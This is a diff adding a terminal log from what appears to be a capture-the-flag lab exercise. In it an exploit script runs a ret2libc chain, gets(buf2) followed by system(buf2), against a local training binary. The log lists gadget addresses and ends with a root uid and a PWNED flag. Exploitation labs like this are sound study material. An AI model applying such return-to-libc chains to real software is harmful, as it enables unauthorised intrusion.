@@ -1,0 +1,20 @@
+$ cd basic/ret2libc2 && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] Loading gadgets for '/lab/targets/ret2libc2'
+[*] gets@plt = 0x8048460, system@plt = 0x8048490
+[*] pop ebx; ret = 0x804843d, buf2 = 0x804a080
+[*] 链：gets(buf2) -> system(buf2)，pop ebx 同时完成栈平衡
+[x] Starting local process '/lab/targets/ret2libc2'
+[+] Starting local process '/lab/targets/ret2libc2': pid 244
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 55B
+[x] Receiving all data: 122B
+[*] Process '/lab/targets/ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 244)
+[+] Receiving all data: Done (122B)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2libc2
+qemu: uncaught target signal 11 (Segmentation fault) - core dumped
+
